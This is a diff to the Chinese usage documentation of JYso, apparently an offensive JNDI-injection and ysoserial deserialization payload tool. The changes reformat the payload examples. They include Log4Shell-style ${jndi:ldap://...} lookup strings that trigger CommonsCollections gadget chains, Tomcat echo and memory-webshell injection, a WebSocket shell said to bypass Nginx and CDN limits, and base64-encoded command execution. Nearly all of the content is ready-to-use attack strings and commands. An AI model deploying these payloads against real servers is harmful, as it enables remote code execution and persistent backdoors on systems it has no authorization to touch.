@@ -39,7 +39,7 @@ java -jar JYso-[version].jar -j -i 127.0.0.1 -u "dc=ex" -p "123456"
 
 先发http请求参数，在发jndi payload
 ```
-jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections6/sethttp
+${jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections6/sethttp}
 ```
 ```shell
 http://127.0.0.1:3456/setPathAlias?a=whoami
@@ -126,10 +126,10 @@ public class Main {
 </details>
 
 + 对于路由完全不可控的情况下，从http处获取
-```shell
-jndi:ldap://127.0.0.1:1389/
 ```
-```shell
+${jndi:ldap://127.0.0.1:1389/}
+```
+```
 http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Base64/d2hvYW1p
 ```
 
@@ -157,16 +157,16 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 + JNDI-Injection-Exploit 用法：
 + 不需要参数时
 ```
-jndi:ldap://127.0.0.1:1389/TomcatBypass/E-TomcatEcho
+${jndi:ldap://127.0.0.1:1389/TomcatBypass/E-TomcatEcho}
 ```
 + 需要参数时
 ```
-jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/-ch Cookiess 
+${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/-ch Cookiess}
 ```
 
 + ysoserial
 ```
--y -g [Gadget] -p "EX-TomcatEcho" 
+java -jar JYso-[version].jar -y -g [Gadget] -p "EX-TomcatEcho" 
 ```
 
 效果图：
@@ -220,7 +220,7 @@ rmi://127.0.0.1:1099/M-MS-RFMSFromThreadF-..#params
 
 + ysoserial
 ```
--y -g [Gadget] -p "[E-EX-MS-MemShellClass]" 
+java -jar JYso-[version].jar -y -g [Gadget] -p "[E-EX-MS-MemShellClass]" 
 ```
 
 * ```cmsMSBYNC```: 绕过Nginx、CDN代理限制的 WebSocket 马，路径`/x`
@@ -242,7 +242,7 @@ rmi://127.0.0.1/E-EX-MemShellClass
 
 + ysoserial
 ```
--y -g [Gadget] -p "[E-EX-MemShellClass]" 
+java -jar JYso-[version].jar -y -g [Gadget] -p "[E-EX-MemShellClass]" 
 ```
 
 ## 1.3.1 命令执行及后门类
@@ -329,7 +329,7 @@ ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:commonscoll
 
 + ysoserial
 ```
--y -g [Gadget] -p "CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000" 
+java -jar JYso-[version].jar -y -g [Gadget] -p "CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000" 
 ```
 
 ---
@@ -659,12 +659,12 @@ java -cp JYso-[version].jar -y com.qi4l.jndi.exploit.JRMPListener 8888 -g Common
 
 + JNDI-Injection-Exploit 用法：
 ```
-jndi:ldap://127.0.0.1:1389/[Basic or TomcatBypass ]/command/base64/[base64cmd]
+${jndi:ldap://127.0.0.1:1389/[Basic or TomcatBypass ]/command/base64/[base64cmd]}
 ```
 
 + ysoserial
 ```
--y -g [Gadget] -p "calc" 
+java -jar JYso-[version].jar -y -g [Gadget] -p "calc" 
 ```
 
 # 2.3 MSF/CS 上线
